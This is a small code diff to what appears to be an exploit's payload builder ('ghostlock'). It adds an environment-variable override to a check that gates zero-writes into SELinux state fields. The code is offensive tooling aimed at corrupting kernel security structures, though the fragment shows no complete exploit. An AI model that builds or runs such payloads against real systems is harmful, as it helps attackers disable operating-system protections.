@@ -1,6 +1,7 @@
 #include "memory/payload_builder.h"
 
 #include <cstring>
+#include <cstdlib>
 
 #include <algorithm>
 #include <array>
@@ -99,7 +100,7 @@ namespace ghostlock::memory {
         /* W1 stores its page-derived value across selinux_state fields. An even
      * byte 2 clears `initialized` and breaks every subsequent SID lookup. */
         if (request->mode == WriteMode::Zero && request->preserve_child &&
-            ((layout->right >> 16) & 1) == 0)
+            ((layout->right >> 16) & 1) == 0 && !getenv("GL_ANY_PAGE"))
             return 0;
         return 1;
     }
